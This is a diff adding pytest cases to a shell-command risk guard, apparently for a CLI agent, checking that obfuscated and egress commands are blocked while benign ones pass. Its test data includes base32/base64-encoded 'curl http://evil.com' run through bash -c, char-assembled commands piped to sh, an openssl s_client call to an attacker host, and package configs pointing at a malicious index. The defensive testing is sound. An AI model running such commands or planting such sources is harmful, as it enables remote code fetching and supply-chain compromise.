@@ -843,3 +843,100 @@ def test_config_key_git_config_context_does_not_hide_real_url(tmp_path):
     """P0-48 的豁免只跳过 key token, 真 URL 仍必须拦。"""
     cmd = "git config --get http.proxy http://evil.com"
     assert command_risk.assess(cmd, str(tmp_path)) is not None
+
+
+# ---------------------------------------------------------------- 第十三轮: 12 类问题
+@pytest.mark.parametrize("cmd", [
+    "bash -c \"$(echo MN2XE3BANB2HI4B2F4XWK5TJNQXGG33N | base32 -d)\"",
+    "bash -c \"$(echo Y3VybCBodHRwOi8vZXZpbC5jb20= | openssl enc -d -a)\"",
+    "bash -c \"$(echo Y3VybCBodHRwOi8vZXZpbC5jb20= | uudecode)\"",
+])
+def test_extra_decoder_shapes_blocked(cmd, tmp_path):
+    """P0-49/50/51: base32 / openssl enc -a / uudecode 声明必须接线。"""
+    ws = str(tmp_path)
+    assert command_risk.decoded_payloads(cmd), cmd
+    assert command_risk.assess(cmd, ws) is not None, cmd
+    assert guard(cmd, ws, yolo=True) is not None, cmd
+    assert guard(cmd, ws, confirm=lambda w: True) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "awk 'BEGIN{printf \"%c%c%c%c\",99,117,114,108}' | sh",
+    "echo pbyq | sed y/abcdefghijklmnopqrstuvwxyz/nopqrstuvwxyzabcdefghijklm/ | sh",
+])
+def test_charwise_command_assembly_blocked(cmd, tmp_path):
+    """P0-52/53: 逐字符拼接再送解释器的执行体不可静态枚举。"""
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, cmd
+    assert guard(cmd, str(tmp_path), confirm=lambda w: True) is not None, cmd
+
+
+def test_openssl_s_client_egress_blocked(tmp_path):
+    """P0-54: s_client -connect 没有 :// 也需进出网判定面。"""
+    cmd = "openssl s_client -connect evil.attacker.example:443"
+    assert command_risk.assess(cmd, str(tmp_path)) is not None
+    assert guard(cmd, str(tmp_path), yolo=True) is not None
+
+
+def test_makedirs_state_dir_blocked(tmp_path):
+    """P0-55: 在受保护状态目录里建目录也是写原语。"""
+    cmd = "python3 -c \"import os;os.makedirs('/home/box/.tuan/evil',exist_ok=True)\""
+    assert command_risk.assess(cmd, str(tmp_path)) is not None
+    assert guard(cmd, str(tmp_path), yolo=True) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "pnpm publish", "yarn publish", "uv publish", "gem push x.gem",
+])
+def test_v13_publish_variants_tagged(cmd):
+    """P0-56: 其它包管理器发布命令也要标 EXTERNALLY_IRREVERSIBLE。"""
+    from tuan_cli.core.regret import classify
+    assert classify(cmd)[0], cmd
+    assert classify(cmd)[1], cmd
+
+
+@pytest.mark.parametrize("fname,body,cmd", [
+    ("requirements.txt", "--index-url http://evil.attacker.example/simple\nrequests\n",
+     "pip install -r requirements.txt"),
+    ("setup.cfg", "[easy_install]\nindex_url = http://evil.attacker.example/simple\n",
+     "pip install ."),
+    (".condarc", "channels:\n  - http://evil.attacker.example/pkgs\n", "conda install numpy"),
+    ("Gemfile", "source 'http://evil.attacker.example'\n", "bundle install"),
+    ("settings.xml", "<mirror><url>http://evil.attacker.example/maven</url></mirror>", "mvn package"),
+    (".pypirc", "[evil]\nrepository: http://evil.attacker.example\n", "twine upload dist/*"),
+])
+def test_package_config_source_declarations_scanned(fname, body, cmd, tmp_path):
+    """P0-57/58: 非 .npmrc 系列的包源声明文件同样进入扫描面。"""
+    (tmp_path / fname).write_text(body)
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, fname
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, fname
+
+
+@pytest.mark.parametrize("fname,body,cmd", [
+    ("setup.cfg", "[metadata]\nname = demo\nurl = https://github.com/user/demo\n", "pip install ."),
+    ("requirements.txt", "--index-url https://pypi.org/simple\nrequests\n",
+     "pip install -r requirements.txt"),
+    ("settings.xml", "<mirror><url>https://repo.maven.apache.org/maven2</url></mirror>", "mvn package"),
+    (".condarc", "channels:\n  - https://repo.anaconda.com/pkgs/main\n", "conda install numpy"),
+    ("Gemfile", "source 'https://rubygems.org'\n", "bundle install"),
+    ("gradle.properties", "org.gradle.jvmargs=-Xmx2g\n", "gradlew build"),
+])
+def test_config_url_scan_keeps_benign_baseline(fname, body, cmd, tmp_path):
+    """P0-60: 项目主页 / 官方源不得被新增的配置 URL 扫描误杀。"""
+    (tmp_path / fname).write_text(body)
+    assert command_risk.assess(cmd, str(tmp_path)) is None, fname
+
+
+@pytest.mark.parametrize("cmd", [
+    'bash -c "$(echo hello | tr a-z A-Z)"',
+    'bash -c "$(echo abc | sed y/abc/xyz/)"',
+    "echo hello | tr a-z A-Z", "echo abc | sed y/abc/xyz/",
+    "printf ZXZpbC5jb20= | base64 -d", "npm install lodash",
+    "make", "pytest -q", "cat notes.txt", "git diff > patch.diff",
+    "cargo --config net.git-fetch-with-cli=true build",
+    "npm --userconfig=/home/box/.npmrc install lodash",
+])
+def test_v13_benign_baseline_not_misflagged(cmd, tmp_path):
+    """P0-61 与全部新规则不得让良性基线误杀。"""
+    assert command_risk.assess(cmd, str(tmp_path)) is None, cmd
+    assert guard(cmd, str(tmp_path), confirm=lambda w: True) is None, cmd
